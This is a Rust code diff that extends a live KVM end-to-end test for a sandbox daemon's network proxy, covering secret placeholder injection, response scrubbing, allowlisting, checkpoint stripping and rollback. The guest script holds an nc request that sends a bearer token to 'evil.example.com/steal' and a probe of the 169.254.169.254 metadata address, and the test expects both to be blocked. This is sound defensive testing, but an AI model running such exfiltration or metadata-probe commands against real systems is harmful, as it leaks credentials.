@@ -1258,6 +1258,46 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
         return;
     }
 
+    // Start an offline host-local mock upstream HTTP server on 127.0.0.1:0 so the real microVM
+    // guest can prove end-to-end HTTP proxy tunneling, secret injection, and response scrubbing.
+    let upstream = TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let upstream_addr = upstream.local_addr().unwrap();
+    let upstream_seen = Arc::new(tokio::sync::Mutex::new(Vec::<String>::new()));
+    let upstream_seen_clone = Arc::clone(&upstream_seen);
+    let upstream_task = tokio::spawn(async move {
+        loop {
+            let Ok((mut sock, _)) = upstream.accept().await else {
+                break;
+            };
+            let seen = Arc::clone(&upstream_seen_clone);
+            tokio::spawn(async move {
+                let mut req_buf = Vec::new();
+                let mut tmp = [0u8; 4096];
+                loop {
+                    match sock.read(&mut tmp).await {
+                        Ok(0) => break,
+                        Ok(n) => {
+                            req_buf.extend_from_slice(&tmp[..n]);
+                            if req_buf.windows(4).any(|w| w == b"\r\n\r\n") {
+                                break;
+                            }
+                        }
+                        Err(_) => return,
+                    }
+                }
+                let req_text = String::from_utf8_lossy(&req_buf).into_owned();
+                seen.lock().await.push(req_text.clone());
+                let body = format!("upstream_seen={req_text}");
+                let resp = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                    body.len()
+                );
+                let _ = sock.write_all(resp.as_bytes()).await;
+                let _ = sock.shutdown().await;
+            });
+        }
+    });
+
     let tmp = TempDir::new().unwrap();
     let sock = tmp.path().join("run").join("pumiced.sock");
     let state_dir = tmp.path().join("state");
@@ -1275,8 +1315,15 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
         "1",
         "--disable-prewarm",
     ]);
-    let spawned = DaemonServer::spawn_with_shutdown(DaemonConfig::from_cli(cli)).unwrap();
-    let mgr = Arc::clone(&spawned.manager);
+    let proxies = Arc::new(ProxyManager::with_options(
+        DEFAULT_PROXY_BIND_ADDR,
+        None,
+        PrivateIpPolicy::AllowLoopbackOnly,
+        ProxyLimits::default(),
+        Arc::new(SystemResolver::default()),
+    ));
+    let mgr = SandboxManager::with_proxy_manager(DaemonConfig::from_cli(cli), proxies).unwrap();
+    let spawned = DaemonServer::spawn_with_manager(mgr.config(), Arc::clone(&mgr)).unwrap();
     let mut client = SandboxServiceClient::new(connect_channel(&sock).await);
 
     let real_secret = "sk-live-never-enters-kvm-guest-77777";
@@ -1287,22 +1334,24 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
     fs::create_dir_all(&host_ws).unwrap();
     fs::write(host_ws.join("hello.txt"), "from-host\n").unwrap();
 
+    let net_cfg = NetworkConfig {
+        enabled: true,
+        allowed_hosts: vec![format!("127.0.0.1:{}", upstream_addr.port())],
+        secrets: vec![SecretPlaceholderConfig {
+            name: "OPENAI_API_KEY".into(),
+            allowed_hosts: vec!["127.0.0.1".into()],
+            host_file_path: secret_file.path().to_string_lossy().into_owned(),
+            ..Default::default()
+        }],
+        deny_connect: false,
+    };
+
     // 1. Boot real microVM with NetworkConfig (default-deny + secret placeholder) +
     //    WorkspaceConfig.
     let created = client
         .create_sandbox(CreateSandboxRequest {
             name: "path-b-kvm".into(),
-            network: Some(NetworkConfig {
-                enabled: true,
-                allowed_hosts: vec!["api.openai.com:443".into()],
-                secrets: vec![SecretPlaceholderConfig {
-                    name: "OPENAI_API_KEY".into(),
-                    allowed_hosts: vec!["api.openai.com".into()],
-                    host_file_path: secret_file.path().to_string_lossy().into_owned(),
-                    ..Default::default()
-                }],
-                deny_connect: false,
-            }),
+            network: Some(net_cfg.clone()),
             workspace: Some(WorkspaceConfig {
                 host_repo_path: host_ws.to_string_lossy().into_owned(),
                 mount_path: "/workspace".into(),
@@ -1318,35 +1367,63 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
         .unwrap();
 
     let net_info = created.network.expect("network info missing");
+    assert_eq!(net_info.proxy_url, "http://127.0.0.1:3128");
     let placeholder = net_info.secret_placeholders["OPENAI_API_KEY"].clone();
     assert!(placeholder.starts_with("pumice_secret_"));
+    assert_ne!(placeholder, real_secret);
     assert_eq!(created.workspace.as_ref().unwrap().branch, "kvm-ws");
 
-    // 2. Run inside real Linux guest: verify env has proxy + placeholder (NEVER real secret) and
-    //    `/workspace/hello.txt` exists without FUSE, then edit it.
+    // 2. Run inside real Linux guest:
+    //    - Verify env has guest loopback proxy + placeholder (NEVER real secret)
+    //    - Verify `/workspace/hello.txt` exists without FUSE, then edit it
+    //    - Connect to `http://127.0.0.1:3128` -> allowlisted upstream receives injected real
+    //      secret and echoed secret is scrubbed back to placeholder before guest reads
+    //    - Unlisted host & 169.254.169.254 return 403
+    let guest_script = format!(
+        "set -eu\n\
+         echo PROXY=$HTTP_PROXY\n\
+         echo KEY=$OPENAI_API_KEY\n\
+         cat /workspace/hello.txt\n\
+         echo from-kvm-guest > /workspace/hello.txt\n\
+         echo '===ALLOW==='\n\
+         printf 'GET http://{upstream_addr}/v1/chat HTTP/1.1\\r\\nHost: {upstream_addr}\\r\\nAuthorization: Bearer %s\\r\\nConnection: close\\r\\n\\r\\n' \"$OPENAI_API_KEY\" | nc 127.0.0.1 3128\n\
+         echo ''\n\
+         echo '===UNLISTED==='\n\
+         printf 'GET http://evil.example.com/steal HTTP/1.1\\r\\nHost: evil.example.com\\r\\nAuthorization: Bearer %s\\r\\nConnection: close\\r\\n\\r\\n' \"$OPENAI_API_KEY\" | nc 127.0.0.1 3128\n\
+         echo ''\n\
+         echo '===IMDS==='\n\
+         printf 'GET http://169.254.169.254/latest/meta-data/ HTTP/1.1\\r\\nHost: 169.254.169.254\\r\\nConnection: close\\r\\n\\r\\n' | nc 127.0.0.1 3128\n\
+         echo ''\n"
+    );
     let mut stream = client
         .run_command(RunCommandRequest {
             sandbox_id: created.id.clone(),
-            argv: vec![
-                "/bin/sh".into(),
-                "-c".into(),
-                "echo PROXY=$HTTP_PROXY; echo KEY=$OPENAI_API_KEY; cat /workspace/hello.txt; echo \
-                 from-kvm-guest > /workspace/hello.txt"
-                    .into(),
-            ],
+            argv: vec!["/bin/sh".into(), "-c".into(), guest_script],
             ..Default::default()
         })
         .await
         .unwrap()
         .into_inner();
     let mut stdout = String::new();
+    let mut stderr = String::new();
+    let mut exit_code = None;
     while let Some(ev) = stream.next().await {
-        if let Some(run_command_event::Event::Stdout(b)) = ev.unwrap().event {
-            stdout.push_str(&String::from_utf8_lossy(&b));
+        match ev.unwrap().event {
+            Some(run_command_event::Event::Stdout(b)) => {
+                stdout.push_str(&String::from_utf8_lossy(&b));
+            }
+            Some(run_command_event::Event::Stderr(b)) => {
+                stderr.push_str(&String::from_utf8_lossy(&b));
+            }
+            Some(run_command_event::Event::Exit(ex)) => {
+                exit_code = Some(ex.exit_code);
+            }
+            None => {}
         }
     }
+    assert_eq!(exit_code, Some(0), "stdout={stdout}\nstderr={stderr}");
     assert!(
-        stdout.contains(&format!("PROXY={}", net_info.proxy_url)),
+        stdout.contains("PROXY=http://127.0.0.1:3128"),
         "stdout: {stdout}"
     );
     assert!(
@@ -1358,6 +1435,35 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
         !stdout.contains(real_secret),
         "SECURITY VIOLATION: real secret inside guest!"
     );
+
+    let (_, after_allow) = stdout.split_once("===ALLOW===").unwrap();
+    let (allow_section, rest) = after_allow.split_once("===UNLISTED===").unwrap();
+    let (unlisted_section, imds_section) = rest.split_once("===IMDS===").unwrap();
+    assert!(
+        allow_section.contains("HTTP/1.1 200"),
+        "allow_section: {allow_section}"
+    );
+    assert!(
+        allow_section.contains(&format!("Bearer {placeholder}")),
+        "scrubbed response missing placeholder: {allow_section}"
+    );
+    assert!(
+        unlisted_section.contains("HTTP/1.1 403"),
+        "unlisted_section: {unlisted_section}"
+    );
+    assert!(
+        imds_section.contains("HTTP/1.1 403"),
+        "imds_section: {imds_section}"
+    );
+    {
+        let seen = upstream_seen.lock().await;
+        assert_eq!(seen.len(), 1);
+        assert!(
+            seen[0].contains(&format!("Bearer {real_secret}")),
+            "upstream did not receive injected real secret: {}",
+            seen[0]
+        );
+    }
 
     // 3. Pull modified workspace from real guest and merge back to host directory.
     let pulled = client
@@ -1389,7 +1495,8 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
     );
 
     // 4. Create checkpoint from this sandbox and fork an OFFLINE child -> verify parent's ephemeral
-    //    proxy URL and secret placeholder were stripped from checkpoint default_env!
+    //    proxy URL and secret placeholder were stripped from checkpoint default_env AND Port 1
+    //    proxy tunnel fails closed when networking is disabled!
     let cp = client
         .create_checkpoint(CreateCheckpointRequest {
             sandbox_id: created.id.clone(),
@@ -1421,7 +1528,11 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
             argv: vec![
                 "/bin/sh".into(),
                 "-c".into(),
-                "echo PROXY=${HTTP_PROXY:-EMPTY}; echo KEY=${OPENAI_API_KEY:-EMPTY}".into(),
+                format!(
+                    "echo PROXY=${{HTTP_PROXY:-EMPTY}}; echo KEY=${{OPENAI_API_KEY:-EMPTY}}; \
+                     OFFLINE_RESP=$(printf 'GET http://{upstream_addr}/v1/chat HTTP/1.1\\r\\nHost: {upstream_addr}\\r\\nConnection: close\\r\\n\\r\\n' | nc 127.0.0.1 3128 || true); \
+                     echo OFFLINE_LEN=${{#OFFLINE_RESP}}"
+                ),
             ],
             ..Default::default()
         })
@@ -1442,24 +1553,108 @@ async fn live_kvm_e2e_network_secret_placeholder_workspace_sync_and_checkpoint_s
         child_out.contains("KEY=EMPTY"),
         "parent placeholder leaked into checkpoint: {child_out}"
     );
+    assert!(
+        child_out.contains("OFFLINE_LEN=0"),
+        "offline sandbox tunnel should fail closed: {child_out}"
+    );
 
-    // 5. Remove sandboxes and verify zero active proxies remain.
-    client
-        .remove_sandbox(RemoveSandboxRequest {
-            sandbox_id: offline_child.id,
-            force: true,
+    // 5. Fork a networked child from `cp`, verify tunnel works, perform `PUT /vm/rollback`,
+    //    and verify post-rollback tunnel works cleanly on the new `epoch_id`.
+    let net_child = client
+        .fork_sandbox(ForkSandboxRequest {
+            checkpoint_id: cp.id.clone(),
+            name: "net-child".into(),
+            network: Some(net_cfg),
+            ..Default::default()
         })
         .await
+        .unwrap()
+        .into_inner()
+        .sandbox
         .unwrap();
-    client
-        .remove_sandbox(RemoveSandboxRequest {
-            sandbox_id: created.id,
-            force: true,
+    let net_child_info = net_child.network.expect("net_child network info");
+    let child_placeholder = net_child_info.secret_placeholders["OPENAI_API_KEY"].clone();
+    assert_ne!(child_placeholder, real_secret);
+
+    let pre_rb_cmd = format!(
+        "printf 'GET http://{upstream_addr}/pre-rb HTTP/1.1\\r\\nHost: {upstream_addr}\\r\\nAuthorization: Bearer %s\\r\\nConnection: close\\r\\n\\r\\n' \"$OPENAI_API_KEY\" | nc 127.0.0.1 3128"
+    );
+    let mut pre_rb_stream = client
+        .run_command(RunCommandRequest {
+            sandbox_id: net_child.id.clone(),
+            argv: vec!["/bin/sh".into(), "-c".into(), pre_rb_cmd],
+            ..Default::default()
         })
         .await
-        .unwrap();
+        .unwrap()
+        .into_inner();
+    let mut pre_rb_out = String::new();
+    while let Some(ev) = pre_rb_stream.next().await {
+        if let Some(run_command_event::Event::Stdout(b)) = ev.unwrap().event {
+            pre_rb_out.push_str(&String::from_utf8_lossy(&b));
+        }
+    }
+    assert!(
+        pre_rb_out.contains("HTTP/1.1 200")
+            && pre_rb_out.contains(&format!("Bearer {child_placeholder}"))
+            && !pre_rb_out.contains(real_secret),
+        "pre-rollback tunnel failed: {pre_rb_out}"
+    );
+
+    let rb = client
+        .rollback_sandbox(RollbackSandboxRequest {
+            sandbox_id: net_child.id.clone(),
+        })
+        .await
+        .unwrap()
+        .into_inner();
+    assert!(rb.epoch_id > net_child.epoch_id);
+
+    let post_rb_cmd = format!(
+        "printf 'GET http://{upstream_addr}/post-rb HTTP/1.1\\r\\nHost: {upstream_addr}\\r\\nAuthorization: Bearer %s\\r\\nConnection: close\\r\\n\\r\\n' \"$OPENAI_API_KEY\" | nc 127.0.0.1 3128"
+    );
+    let mut post_rb_stream = client
+        .run_command(RunCommandRequest {
+            sandbox_id: net_child.id.clone(),
+            argv: vec!["/bin/sh".into(), "-c".into(), post_rb_cmd],
+            ..Default::default()
+        })
+        .await
+        .unwrap()
+        .into_inner();
+    let mut post_rb_out = String::new();
+    while let Some(ev) = post_rb_stream.next().await {
+        if let Some(run_command_event::Event::Stdout(b)) = ev.unwrap().event {
+            post_rb_out.push_str(&String::from_utf8_lossy(&b));
+        }
+    }
+    assert!(
+        post_rb_out.contains("HTTP/1.1 200")
+            && post_rb_out.contains(&format!("Bearer {child_placeholder}"))
+            && !post_rb_out.contains(real_secret),
+        "post-rollback tunnel failed on new epoch_id {}: {post_rb_out}",
+        rb.epoch_id
+    );
+    {
+        let seen = upstream_seen.lock().await;
+        assert_eq!(seen.len(), 3);
+        assert!(seen[2].contains("/post-rb"));
+        assert!(seen[2].contains(&format!("Bearer {real_secret}")));
+    }
+
+    // 6. Remove sandboxes and verify zero active proxies remain.
+    for id in [offline_child.id, net_child.id, created.id] {
+        client
+            .remove_sandbox(RemoveSandboxRequest {
+                sandbox_id: id,
+                force: true,
+            })
+            .await
+            .unwrap();
+    }
     assert_eq!(mgr.proxies().active_count(), 0);
 
+    upstream_task.abort();
     let _ = spawned.shutdown_tx.send(());
     spawned.task.await.unwrap().unwrap();
 }
